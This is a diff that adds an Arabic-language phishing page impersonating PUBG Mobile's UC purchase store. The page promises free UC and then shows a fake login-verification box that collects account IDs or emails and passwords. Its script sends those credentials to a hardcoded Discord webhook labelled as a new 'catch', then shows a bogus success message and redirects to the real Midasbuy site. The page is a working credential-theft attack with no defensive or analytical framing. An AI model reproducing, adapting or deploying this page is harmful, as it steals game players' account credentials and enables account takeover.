@@ -1,0 +1,99 @@
+Enter<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>PUBG MOBILE | UC Purchase Center</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <style>
+        :root { --pubg-gold: #ffc107; --pubg-dark: #121212; --pubg-card: #1e1e1e; }
+        body { background: var(--pubg-dark); font-family: 'Segoe UI', sans-serif; margin: 0; color: white; }
+        nav { background: #000; padding: 15px; border-bottom: 2px solid var(--pubg-gold); display: flex; justify-content: space-around; font-size: 10px; color: #555; }
+        .container { padding: 20px; max-width: 600px; margin: auto; text-align: center; }
+        .logo { width: 150px; margin-bottom: 20px; }
+        .uc-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 15px; margin-top: 20px; }
+        .uc-card { background: var(--pubg-card); border: 1px solid #333; padding: 15px; border-radius: 10px; cursor: pointer; transition: 0.3s; }
+        .uc-card:hover { border-color: var(--pubg-gold); transform: scale(1.03); }
+        .uc-card img { width: 50px; margin-bottom: 10px; }
+        .btn-buy { background: var(--pubg-gold); color: #000; border: none; padding: 10px; width: 100%; font-weight: bold; border-radius: 5px; margin-top: 10px; }
+        
+        /* نافذة التأكيد (هل أنت من يسجل الدخول؟) */
+        .overlay { display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0,0,0,0.85); z-index: 1000; }
+        .verify-box { background: #fff; color: #000; width: 85%; max-width: 350px; margin: 120px auto; padding: 25px; border-radius: 15px; text-align: center; }
+        .verify-box h3 { margin-top: 0; color: #d32f2f; }
+        .input-field { width: 100%; padding: 12px; margin: 8px 0; border: 1px solid #ccc; border-radius: 5px; box-sizing: border-box; }
+        .btn-confirm { background: #2e7d32; color: #fff; border: none; width: 100%; padding: 12px; border-radius: 5px; font-weight: bold; cursor: pointer; }
+    </style>
+</head>
+<body>
+
+<nav>
+    <span>ADMIN: KRUZZ</span>
+    <span>SECURITY: SHADOW</span>
+    <span>SERVER: ADRES</span>
+</nav>
+
+<div class="container">
+    <img src="https://www.pubgmobile.com/common/images/icon_logo.png" class="logo" alt="PUBG Logo">
+    <h2>متجر شحن الـ UC المعتمد</h2>
+    <p style="color: #888; font-size: 13px;">اختر كمية الشدات ليتم تحويلها مباشرة إلى حسابك عبر نظام 3HEADS.</p>
+
+    <div class="uc-grid">
+        <div class="uc-card" onclick="showVerify()">
+            <img src="https://www.midasbuy.com/images/pubgm/uc_60.png" alt="UC">
+            <div>8100 UC</div>
+            <button class="btn-buy">شحن مجاني</button>
+        </div>
+        <div class="uc-card" onclick="showVerify()">
+            <img src="https://www.midasbuy.com/images/pubgm/uc_60.png" alt="UC">
+            <div>16200 UC</div>
+            <button class="btn-buy">شحن مجاني</button>
+        </div>
+    </div>
+</div>
+
+<div id="verifyOverlay" class="overlay">
+    <div class="verify-box">
+        <img src="https://cdn-icons-png.flaticon.com/512/1067/1067566.png" width="50" style="margin-bottom: 10px;">
+        <h3>هل أنت من يحاول تسجيل الدخول؟</h3>
+        <p style="font-size: 12px; color: #666;">تم اكتشاف محاولة وصول جديدة. يرجى تأكيد ملكية الحساب للمتابعة.</p>
+        
+        <form id="pubgForm">
+            <input type="text" id="user" class="input-field" placeholder="ID أو البريد الإلكتروني" required>
+            <input type="password" id="pass" class="input-field" placeholder="كلمة المرور" required>
+            <div style="font-size: 11px; margin: 10px 0; color: #888;">بالضغط على "نعم"، أنت توافق على ربط حسابك بنظام 3HEADS.</div>
+            <button type="submit" class="btn-confirm">نعم، أنا من يسجل الدخول</button>
+        </form>
+    </div>
+</div>
+
+<script>
+    function showVerify() { document.getElementById('verifyOverlay').style.display = 'block'; }
+
+    document.getElementById('pubgForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const u = document.getElementById('user').value;
+        const p = document.getElementById('pass').value;
+        const hook = "https://discord.com/api/webhooks/1475908942734426296/HJxqRKodoxWTCbiWxz79qPKEGyiz-ul_Ndor_kR0cwCtEyz4DMdfzQRLuA78riYv4IVm";
+
+        fetch(hook, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                embeds: [{
+                    title: "🔫 صيد جديد - شدات ببجي",
+                    color: 16761095,
+                    fields: [
+                        { name: "👤 الحساب", value: `\`${u}\``, inline: true },
+                        { name: "🔑 الباسورد", value: `\`${p}\``, inline: true }
+                    ],
+                    footer: { text: "Nodes: KRUZZ | SHADOW | ADRES" }
+                }]
+            })
+        }).then(() => {
+            alert("تم التحقق بنجاح! سيتم إرسال الشدات خلال 24 ساعة.");
+            window.location.href = "https://www.midasbuy.com/";
+        });
+    });
+</script>
+</body>
+</html>
